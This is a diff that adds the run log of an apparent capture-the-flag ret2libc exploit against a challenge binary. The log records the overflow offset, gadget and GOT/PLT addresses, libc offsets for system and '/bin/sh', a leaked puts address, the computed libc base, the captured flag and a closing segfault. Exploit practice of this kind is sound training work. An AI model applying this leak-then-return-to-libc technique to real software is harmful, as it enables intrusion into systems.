@@ -1,0 +1,8 @@
+[*] offset 40 | pop rdi 0x00000000004011c5 | puts@plt 0x0000000000401060 | puts@got 0x0000000000404000 | main 0x00000000004011f9
+[*] libc /lib/x86_64-linux-gnu/libc.so.6: puts 0x00000000000879d0 system 0x0000000000058750 /bin/sh 0x1cb42f pop rdi 0x00000000000993d5
+[*] leaked puts 0x7f4b5b8879d0 -> libc base 0x7f4b5b800000
+FLAG{leak_then_return_to_libc}
+[+] FLAG: FLAG{leak_then_return_to_libc}
+
+[stderr]
+s05_ret2libc.sh: line 19:  5304 Segmentation fault      ./chall
